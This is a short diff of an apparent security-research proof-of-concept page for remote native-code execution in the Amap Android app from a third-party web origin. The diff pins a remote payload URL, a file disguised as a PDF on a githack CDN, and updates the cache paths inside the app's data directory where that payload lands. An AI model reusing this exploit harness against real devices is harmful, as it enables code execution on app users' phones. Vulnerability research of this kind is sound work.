@@ -3,13 +3,13 @@
 <title>Amap uniInterface remote native execution</title>
 <body>Third-party origin remote native-code execution test</body>
 <script>
-var payloadUrl = 'https://rawcdn.githack.com/pkkulczyk/amap-rce-research/master/payload.pdf?v=2';
+var payloadUrl = 'https://rawcdn.githack.com/pkkulczyk/amap-rce-research/49df74033d82a5ee0fe9317648d94e1e6cc4c39e/payload.pdf';
 var payloadPaths = {
   'http://10.0.2.2:8000': '/data/data/com.autonavi.minimap/cache/h5_files/4a33a00ec87c4ec8e514866234b8ae6b.pdf',
   'http://www.example.com:8000': '/data/data/com.autonavi.minimap/cache/h5_files/f2336f61def9b4eddd748849ac79ae34.pdf',
   'https://raw.githubusercontent.com': '/data/data/com.autonavi.minimap/cache/h5_files/0b80b040f32c7bd44cfdcfc0209e9f64.pdf',
-  'https://raw.githack.com': '/data/data/com.autonavi.minimap/cache/h5_files/dc7f241aad83d75118d056e384795f64.pdf',
-  'https://rawcdn.githack.com': '/data/data/com.autonavi.minimap/cache/h5_files/dc7f241aad83d75118d056e384795f64.pdf'
+  'https://raw.githack.com': '/data/data/com.autonavi.minimap/cache/h5_files/e345230713f9a57b01adabdc06a9f7b2.pdf',
+  'https://rawcdn.githack.com': '/data/data/com.autonavi.minimap/cache/h5_files/e345230713f9a57b01adabdc06a9f7b2.pdf'
 };
 var payloadPath = payloadPaths[location.origin];
 function report(name, value) {
